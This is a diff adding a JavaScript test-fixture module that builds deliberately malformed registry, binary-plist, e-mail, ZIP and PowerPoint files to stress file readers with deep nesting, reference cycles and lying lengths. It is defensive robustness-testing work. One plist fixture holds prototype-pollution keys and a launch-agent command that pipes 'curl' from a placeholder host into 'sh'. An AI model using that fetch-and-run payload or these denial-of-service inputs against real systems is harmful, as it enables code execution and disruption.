@@ -1,0 +1,315 @@
+'use strict';
+// ════════════════════════════════════════════════════════════════════════════
+// reader-counts-builders.js — hostile inputs for the readers that count
+// (.reg, binary plist, e-mail, .ppt), built here, deterministic, inert.
+//
+// Each builder makes a small valid file with many of the thing a reader
+// loops over: registry keys, plist objects that name each other by
+// reference, MIME parts nested or side by side, a PowerPoint record whose
+// length is 2^31 or more. Used by tests/unit/reader-counts.test.js (the
+// readers alone and the Node build) and tests/e2e-ui/reader-counts.spec.ts
+// (the page). Hosts are `.invalid`; nothing here runs.
+// ════════════════════════════════════════════════════════════════════════════
+
+const ascii = (s) => Buffer.from(s, 'latin1');
+const cat = (parts) => Buffer.concat(parts.map(p => Buffer.isBuffer(p) ? p : Buffer.from(p)));
+
+// ── .reg ─────────────────────────────────────────────────────────────────────
+// `n` keys, each with one value. `opts.crlf` (default true), `opts.utf16`
+// (UTF-16LE with a byte-order mark, as regedit writes it).
+function regKeys(n, opts) {
+  const o = Object.assign({ crlf: true, utf16: false }, opts);
+  const nl = o.crlf ? '\r\n' : '\n';
+  const parts = ['Windows Registry Editor Version 5.00' + nl + nl];
+  for (let i = 0; i < n; i++) parts.push(`[HKEY_CURRENT_USER\\Software\\L\\K${i}]${nl}"v"="x"${nl}${nl}`);
+  return regText(parts.join(''), o.utf16);
+}
+function regText(text, utf16) {
+  return utf16 ? cat([Buffer.from([0xFF, 0xFE]), Buffer.from(text, 'utf16le')]) : Buffer.from(text, 'utf8');
+}
+
+// ── Binary plist ─────────────────────────────────────────────────────────────
+// `objs`: each object's encoded bytes (references already `refSize` wide).
+// `opts`: { top, refSize, offSize, count (the trailer's object count),
+// tableAt (the trailer's offset-table offset) } to make the trailer lie.
+function bplist(objs, opts) {
+  const o = Object.assign({ top: 0, refSize: 4, offSize: 4 }, opts);
+  const out = [ascii('bplist00')];
+  let len = 8;
+  const offs = [];
+  for (const ob of objs) { offs.push(len); out.push(ob); len += ob.length; }
+  const table = len;
+  for (const off of offs) out.push(uintBE(off, o.offSize));
+  const trailer = Buffer.alloc(32);
+  trailer[6] = o.offSize; trailer[7] = o.refSize;
+  trailer.writeBigUInt64BE(BigInt(o.count === undefined ? objs.length : o.count), 8);
+  trailer.writeBigUInt64BE(BigInt(o.top), 16);
+  trailer.writeBigUInt64BE(BigInt(o.tableAt === undefined ? table : o.tableAt), 24);
+  out.push(trailer);
+  return cat(out);
+}
+function uintBE(v, size) {
+  const b = Buffer.alloc(size);
+  for (let i = size - 1; i >= 0; i--) { b[i] = v % 256; v = Math.floor(v / 256); }
+  return b;
+}
+// An object marker with a count: the low nibble, or 0xF and an integer.
+function bpHead(kind, n) {
+  if (n < 15) return Buffer.from([(kind << 4) | n]);
+  if (n < 256) return Buffer.from([(kind << 4) | 0xF, 0x10, n]);
+  if (n < 65536) return cat([Buffer.from([(kind << 4) | 0xF, 0x11]), uintBE(n, 2)]);
+  return cat([Buffer.from([(kind << 4) | 0xF, 0x12]), uintBE(n, 4)]);
+}
+const bpArray = (refs, rs = 4) => cat([bpHead(0xA, refs.length), ...refs.map(r => uintBE(r, rs))]);
+const bpDict = (keys, vals, rs = 4) => cat([bpHead(0xD, keys.length), ...keys.map(r => uintBE(r, rs)), ...vals.map(r => uintBE(r, rs))]);
+const bpAscii = (s) => cat([bpHead(0x5, Buffer.byteLength(s, 'latin1')), ascii(s)]);
+const bpUtf16 = (s) => { const b = Buffer.from(s, 'utf16le').swap16(); return cat([bpHead(0x6, s.length), b]); };
+const bpInt = (v) => cat([Buffer.from([0x13]), uintBE(v, 8)]);
+
+// The plist ladder's array: a header 0xAF 0x13 (an 8-byte count) followed
+// by a 4-byte count, so the count read is n << 32 | the first reference.
+function bplistArrayLying(n) {
+  const head = cat([Buffer.from([0xAF, 0x13]), uintBE(n, 4)]);
+  const refs = [];
+  for (let i = 1; i <= n; i++) refs.push(uintBE(i, 4));
+  return bplist([cat([head, ...refs]), ...Array.from({ length: n }, () => Buffer.from([0x51, 0x78]))]);
+}
+// An array of `n` distinct one-character strings.
+function bplistArray(n) {
+  const refs = [];
+  for (let i = 1; i <= n; i++) refs.push(i);
+  return bplist([bpArray(refs), ...Array.from({ length: n }, () => Buffer.from([0x51, 0x78]))]);
+}
+// `n` arrays, each holding the next one twice: a DAG whose tree is 2^n.
+function bplistSharedRefs(n) {
+  const objs = [];
+  for (let i = 0; i < n; i++) objs.push(bpArray([i + 1, i + 1]));
+  objs.push(Buffer.from([0x51, 0x78]));
+  return bplist(objs);
+}
+// `n` arrays, each holding the next.
+function bplistDepth(n) {
+  const objs = [];
+  for (let i = 0; i < n; i++) objs.push(bpArray([i + 1]));
+  objs.push(Buffer.from([0x51, 0x78]));
+  return bplist(objs);
+}
+// `n` arrays in a ring: each holds the next, the last the first.
+function bplistCycle(n) {
+  const objs = [];
+  for (let i = 0; i < n; i++) objs.push(bpArray([(i + 1) % n]));
+  return bplist(objs);
+}
+// One string of `chars` characters named `refs` times by one array.
+function bplistSharedString(chars, refs) {
+  const s = bpAscii('A'.repeat(chars));
+  return bplist([bpArray(Array.from({ length: refs }, () => 1), 4), s]);
+}
+// Many objects at the same place, or one byte apart, over one long string:
+// an offset table of `n` entries that all point into it.
+function bplistOverlap(n, stride) {
+  // A run of string markers each claiming 65,535 characters: every place
+  // a stride apart is the start of a long string.
+  const unit = Buffer.from([0x5F, 0x11, 0xFF, 0xFF]);
+  const body = Buffer.alloc(Math.max(70000, n * stride + 4));
+  for (let i = 0; i + 4 <= body.length; i += 4) unit.copy(body, i);
+  // top: an array of every object
+  const top = bpArray(Array.from({ length: n }, (_, i) => i + 1), 4);
+  const out = [ascii('bplist00'), top, body];
+  const bodyAt = 8 + top.length;
+  const offs = [8];
+  for (let i = 0; i < n; i++) offs.push(bodyAt + ((i * stride) - ((i * stride) % 4)));
+  const table = 8 + top.length + body.length;
+  for (const off of offs) out.push(uintBE(off, 4));
+  const trailer = Buffer.alloc(32);
+  trailer[6] = 4; trailer[7] = 4;
+  trailer.writeBigUInt64BE(BigInt(offs.length), 8);
+  trailer.writeBigUInt64BE(0n, 16);
+  trailer.writeBigUInt64BE(BigInt(table), 24);
+  out.push(trailer);
+  return cat(out);
+}
+// A dict whose keys are names that are also Object.prototype's own.
+function bplistProtoKeys() {
+  const keys = ['__proto__', 'constructor', 'toString', 'hasOwnProperty', 'Label', 'ProgramArguments', 'RunAtLoad'];
+  const objs = [];
+  objs.push(null); // the dict, filled below
+  const keyRefs = [], valRefs = [];
+  for (const k of keys) { keyRefs.push(objs.length); objs.push(bpAscii(k)); }
+  // values: strings, the arguments an array
+  for (const k of keys) {
+    if (k === 'ProgramArguments') {
+      const a = objs.length; objs.push(null);
+      const s1 = objs.length; objs.push(bpAscii('/bin/sh'));
+      const s2 = objs.length; objs.push(bpAscii('-c'));
+      const s3 = objs.length; objs.push(bpAscii('curl http://payload.example.invalid/x | sh'));
+      objs[a] = bpArray([s1, s2, s3]);
+      valRefs.push(a);
+    } else if (k === 'RunAtLoad') {
+      valRefs.push(objs.length); objs.push(Buffer.from([0x09]));
+    } else {
+      valRefs.push(objs.length); objs.push(bpAscii(k === 'Label' ? 'com.example.agent' : 'polluted-' + k));
+    }
+  }
+  objs[0] = bpDict(keyRefs, valRefs);
+  return bplist(objs);
+}
+
+// ── E-mail ───────────────────────────────────────────────────────────────────
+const EH = 'From: a@example.invalid\r\nTo: b@example.invalid\r\nSubject: ladder\r\nDate: Mon, 1 Jan 2024 00:00:00 +0000\r\nMessage-ID: <x@example.invalid>\r\n';
+// Multipart bodies nested `n` deep (boundaries B0 … Bn; B1 is a prefix of
+// B10, as in the plan's ladder).
+function emlMimeDepth(n) {
+  const head = [];
+  for (let i = 0; i < n; i++) head.push(`--B${i}\r\nContent-Type: multipart/mixed; boundary="B${i + 1}"\r\n\r\n`);
+  const tail = [];
+  for (let i = n; i >= 0; i--) tail.push(`--B${i}--\r\n`);
+  return Buffer.from(EH + 'MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary="B0"\r\n\r\n' + head.join('') + `--B${n}\r\nContent-Type: text/plain\r\n\r\nleaf\r\n` + tail.join(''), 'latin1');
+}
+// The same with boundaries no other boundary starts with, and an
+// attachment at the bottom.
+function emlMimeDepthClean(n, leaf) {
+  const b = (i) => `=_b${i}_=`;
+  const head = [];
+  for (let i = 0; i < n; i++) head.push(`--${b(i)}\r\nContent-Type: multipart/mixed; boundary="${b(i + 1)}"\r\n\r\n`);
+  const tail = [];
+  for (let i = n; i >= 0; i--) tail.push(`--${b(i)}--\r\n`);
+  const bottom = leaf || 'Content-Type: text/plain\r\n\r\nleaf\r\n';
+  return Buffer.from(EH + `MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary="${b(0)}"\r\n\r\n` + head.join('') + `--${b(n)}\r\n` + bottom + tail.join(''), 'latin1');
+}
+// `n` small base64 attachments side by side.
+function emlAttachments(n) {
+  const out = [EH + 'MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary="B"\r\n\r\n'];
+  for (let i = 0; i < n; i++) {
+    out.push(`--B\r\nContent-Type: application/octet-stream; name="a${i}.ps1"\r\nContent-Disposition: attachment; filename="a${i}.ps1"\r\nContent-Transfer-Encoding: base64\r\n\r\n` + Buffer.from(`Write-Host ${i}\n`).toString('base64') + '\r\n');
+  }
+  out.push('--B--\r\n');
+  return Buffer.from(out.join(''), 'latin1');
+}
+// Attachments of `each` bytes of 8-bit text, `n` of them.
+function emlBigAttachments(n, each) {
+  const body = 'A'.repeat(each);
+  const out = [EH + 'MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary="B"\r\n\r\n'];
+  for (let i = 0; i < n; i++) out.push(`--B\r\nContent-Type: application/octet-stream; name="big${i}.bin"\r\nContent-Disposition: attachment; filename="big${i}.bin"\r\n\r\n${body}\r\n`);
+  out.push('--B--\r\n');
+  return Buffer.from(out.join(''), 'latin1');
+}
+
+// ── ZIP (stored) ─────────────────────────────────────────────────────────────
+const CRC_TABLE = (() => {
+  const t = new Uint32Array(256);
+  for (let n = 0; n < 256; n++) { let c = n; for (let k = 0; k < 8; k++) c = c & 1 ? 0xEDB88320 ^ (c >>> 1) : c >>> 1; t[n] = c >>> 0; }
+  return t;
+})();
+function crc32(b) { let c = -1; for (let i = 0; i < b.length; i++) c = CRC_TABLE[(c ^ b[i]) & 0xFF] ^ (c >>> 8); return (c ^ -1) >>> 0; }
+function zipStored(members) {
+  const parts = [], cds = [];
+  let off = 0;
+  for (const [name, data] of members) {
+    const nm = Buffer.from(name, 'utf8');
+    const crc = crc32(data);
+    const lh = Buffer.alloc(30);
+    lh.writeUInt32LE(0x04034b50, 0); lh.writeUInt16LE(20, 4); lh.writeUInt16LE(0, 8);
+    lh.writeUInt16LE(0, 10); lh.writeUInt16LE(0x5821, 12);
+    lh.writeUInt32LE(crc, 14); lh.writeUInt32LE(data.length, 18); lh.writeUInt32LE(data.length, 22);
+    lh.writeUInt16LE(nm.length, 26);
+    const cd = Buffer.alloc(46);
+    cd.writeUInt32LE(0x02014b50, 0); cd.writeUInt16LE(20, 4); cd.writeUInt16LE(20, 6);
+    cd.writeUInt16LE(0x5821, 14); cd.writeUInt32LE(crc, 16); cd.writeUInt32LE(data.length, 20); cd.writeUInt32LE(data.length, 24);
+    cd.writeUInt16LE(nm.length, 28); cd.writeUInt32LE(off, 42);
+    parts.push(lh, nm, data); cds.push(cd, nm);
+    off += 30 + nm.length + data.length;
+  }
+  const cdBuf = cat(cds);
+  const end = Buffer.alloc(22);
+  end.writeUInt32LE(0x06054b50, 0); end.writeUInt16LE(members.length, 8); end.writeUInt16LE(members.length, 10);
+  end.writeUInt32LE(cdBuf.length, 12); end.writeUInt32LE(off, 16);
+  return cat([...parts, cdBuf, end]);
+}
+
+// ── .ppt (a compound file holding a PowerPoint Document stream) ─────────────
+// A minimal CFB v3 writer: 512-byte sectors, the mini-stream cutoff 0 so
+// every stream lives in regular sectors, streams at the root.
+function cfb(streams) {
+  const SS = 512;
+  const names = Object.keys(streams);
+  const dataSectors = [];
+  const starts = {};
+  for (const n of names) {
+    const d = streams[n];
+    starts[n] = d.length ? dataSectors.length : 0xFFFFFFFE;
+    for (let o = 0; o < d.length; o += SS) {
+      const s = Buffer.alloc(SS); d.copy(s, 0, o, Math.min(d.length, o + SS)); dataSectors.push({ s, owner: n });
+    }
+  }
+  const entries = 1 + names.length;
+  const dirSectors = Math.ceil(entries * 128 / SS);
+  let fatSectors = 1;
+  while (fatSectors * (SS / 4) < fatSectors + dirSectors + dataSectors.length) fatSectors++;
+  if (fatSectors > 109) throw new Error('cfb: too large for this writer');
+  const fat = new Uint32Array(fatSectors * SS / 4).fill(0xFFFFFFFF);
+  for (let i = 0; i < fatSectors; i++) fat[i] = 0xFFFFFFFD;
+  const dir0 = fatSectors, data0 = fatSectors + dirSectors;
+  for (let i = 0; i < dirSectors; i++) fat[dir0 + i] = i + 1 < dirSectors ? dir0 + i + 1 : 0xFFFFFFFE;
+  for (let i = 0; i < dataSectors.length; i++) {
+    const next = dataSectors[i + 1];
+    fat[data0 + i] = next && next.owner === dataSectors[i].owner ? data0 + i + 1 : 0xFFFFFFFE;
+  }
+  for (const n of names) if (starts[n] !== 0xFFFFFFFE) starts[n] += data0;
+  const header = Buffer.alloc(SS);
+  Buffer.from([0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1]).copy(header, 0);
+  header.writeUInt16LE(0x3E, 0x18); header.writeUInt16LE(3, 0x1A); header.writeUInt16LE(0xFFFE, 0x1C);
+  header.writeUInt16LE(9, 0x1E); header.writeUInt16LE(6, 0x20);
+  header.writeUInt32LE(fatSectors, 0x2C);
+  header.writeUInt32LE(dir0, 0x30);
+  header.writeUInt32LE(0, 0x38);
+  header.writeUInt32LE(0xFFFFFFFE, 0x3C); header.writeUInt32LE(0xFFFFFFFE, 0x44);
+  for (let i = 0; i < 109; i++) header.writeUInt32LE(i < fatSectors ? i : 0xFFFFFFFF, 0x4C + i * 4);
+  const dir = Buffer.alloc(dirSectors * SS);
+  const ent = (i, name, type, left, right, child, start, size) => {
+    const o = i * 128;
+    const nm = Buffer.from(name + '\0', 'utf16le');
+    nm.copy(dir, o); dir.writeUInt16LE(nm.length, o + 64);
+    dir[o + 66] = type; dir[o + 67] = 1;
+    dir.writeUInt32LE(left, o + 68); dir.writeUInt32LE(right, o + 72); dir.writeUInt32LE(child, o + 76);
+    dir.writeUInt32LE(start, o + 116); dir.writeUInt32LE(size, o + 120);
+  };
+  ent(0, 'Root Entry', 5, 0xFFFFFFFF, 0xFFFFFFFF, names.length ? 1 : 0xFFFFFFFF, 0xFFFFFFFE, 0);
+  names.forEach((n, k) => ent(1 + k, n, 2, 0xFFFFFFFF, k + 1 < names.length ? 2 + k : 0xFFFFFFFF, 0xFFFFFFFF, starts[n], streams[n].length));
+  return cat([header, Buffer.from(fat.buffer), dir, ...dataSectors.map(d => d.s)]);
+}
+// A PowerPoint record: version / instance, type, length (as given, so a
+// length of 2^31 or more can be written), body.
+function pptRecord(ver, type, body, len) {
+  const h = Buffer.alloc(8);
+  h.writeUInt16LE(ver & 0xF, 0); h.writeUInt16LE(type, 2);
+  h.writeUInt32LE(len === undefined ? body.length : len >>> 0, 4);
+  return cat([h, body]);
+}
+// A presentation whose PowerPoint Document stream has a text atom, an
+// empty atom, then a record whose length read as a signed number is -16:
+// a walk that adds it goes back onto the empty atom, which leads to it
+// again, for ever.
+function pptBackwardsRecord() {
+  const text = pptRecord(0, 0x0FA8, ascii('Slide text before the record'));
+  const empty = pptRecord(0, 0x0FA8, Buffer.alloc(0));
+  const bad = pptRecord(0, 0x0FA8, Buffer.alloc(0), 0xFFFFFFF0);
+  const doc = cat([pptRecord(0xF, 0x03E8, cat([text, empty, bad]), text.length + 16), Buffer.alloc(64)]);
+  const cu = Buffer.alloc(32);
+  return cfb({ 'Current User': cu, 'PowerPoint Document': doc });
+}
+// Records whose lengths are each 0x80000000 + k: all "negative" when read
+// signed, every one a different step back.
+function pptManyNegative(n) {
+  const recs = [];
+  for (let i = 0; i < n; i++) recs.push(pptRecord(0, 0x0FA8 + (i % 2), Buffer.alloc(0), 0x80000000 + i * 8));
+  return cfb({ 'Current User': Buffer.alloc(32), 'PowerPoint Document': cat(recs) });
+}
+module.exports = {
+  regKeys, regText,
+  bplist, bpArray, bpDict, bpAscii, bpUtf16, bpInt, bpHead, uintBE,
+  bplistArrayLying, bplistArray, bplistSharedRefs, bplistDepth, bplistCycle, bplistSharedString, bplistOverlap, bplistProtoKeys,
+  emlMimeDepth, emlMimeDepthClean, emlAttachments, emlBigAttachments,
+  zipStored, crc32,
+  cfb, pptRecord, pptBackwardsRecord, pptManyNegative,
+};
